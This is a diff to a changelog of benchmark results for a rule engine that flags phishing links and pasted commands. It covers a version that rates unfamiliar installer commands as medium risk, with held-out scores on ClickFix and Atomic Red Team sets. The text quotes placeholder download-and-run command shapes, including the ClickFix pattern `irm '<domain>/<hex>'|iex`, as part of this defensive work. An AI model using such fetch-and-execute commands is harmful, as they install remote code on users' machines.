@@ -4,6 +4,29 @@ Results of `safetycatch-engine` on public, permissively licensed datasets. The m
 
 **Read this first.** SafetyCatch is a rule engine that looks at one string at a time (a link, a pasted command, a text message) with no reputation feeds, no page content and no network. On link-only phishing detection it is weak by design; it is strongest on the "paste and run" step and on high-precision warnings. The 0.1.2 numbers come from the test split, run once after the rules were frozen.
 
+## 0.1.14 (2026-12-04): honest installers the engine does not know
+
+0.1.5 showed that 78% of honest install commands from projects missing from the installer list were flagged, and adding their hosts to the list only fixed those hosts. 0.1.14 judges the shape instead. A download-and-run command whose address names an install script (`/install.sh`, `get.<project>`, `sh.<project>`), on one plain domain that is not shared hosting, with nothing else suspicious, gets the medium finding `cmd.unlisted-installer` ("downloads and runs an install script from <host>") instead of the attack findings.
+
+The rule was tuned on the first two installer sets with the installer list removed, and on the dev half of the ClickFix Observer templates. A **third set of 50 honest installers** (`bench/legit-installers-3.json`, 35 Unix and 15 Windows, none in the earlier sets or the list, each command found word for word on its official page) was collected while the rule was being written and run once after the freeze, together with the other held-out sets.
+
+| Rated high or above (the paste guard replaces the clipboard, the agent guard blocks) | 0.1.13 | 0.1.14 |
+|---|---:|---:|
+| **Third installer set, 50 honest commands (held out)** | **47 (94%)** | **13 (26%)** |
+| ClickFix Observer, unread half of the templates, 399 attacks (held out) | 353 (88.5%) | 353 (88.5%) |
+| ClickFix Command Catalog, 52 attack techniques (held out) | 39 | 38 |
+| ClickGrab after 2026-02, 3 attacks (held out) | 2 | 2 |
+| Atomic Red Team, test half, 781 | 67 | 67 |
+| NL2Bash + tldr, test half, 21,102 honest | 35 | 34 |
+
+- **Medium or above ("flagged") did not change on any dataset.** The installers are still flagged (47 of 50): they are now a question with an honest description instead of an attack warning. This is the behaviour 0.1.5 asked for. The benchmark table now has a "high or above" section for command sets, because "flagged" cannot show this change.
+- **One attack technique in the Command Catalog went from high to medium.** It is still flagged. It was not read, so the Catalog stays held out.
+- **Why not more:** the 13 that stay high are bare addresses (`curl https://<project>.sh | sh`), scripts on shared hosting such as GitHub raw files, and addresses whose install word is only in a folder name. On the dev half, about 500 of 532 ClickFix payloads are `irm '<domain>/<16 hex digits>'|iex`, the same shape as an honest `irm https://<project>/install.ps1 | iex` except for the address, so the address has to carry the evidence.
+- **The limit:** an attacker who names a script `install.sh` on a domain of their own gets the medium finding too. A list cannot keep up with honest projects, and a shape can be copied; medium with "run it only if you copied it from the project's own site" is the compromise. Signals the apps have and the engine does not (the text came from a web page that wrote to the clipboard) are on the roadmap (0.3).
+- OpenPhish on the held-out split: 3,341 of 17,801 caught and 196 false alarms in 57,094 honest links (0.1.5: 3,330 and 193). The link rules were not changed in 0.1.14; the difference comes from 0.1.6–0.1.13, which were not run on this split.
+
+Raw numbers: `bench/results/holdout-0.1.14.json`, `test-0.1.14.json`.
+
 ## 0.1.13 (2026-12-03): French and Spanish
 
 French and Spanish were the next-largest IMC25 groups and had no honest data at all. 0.1.13 adds the Spanish and French parts of MASSIVE and 32 hand-written honest service messages (written before the rules), then adds patterns for the largest missed families seen in the dev half. Test half run once (`bench/results/test-0.1.13.json`).
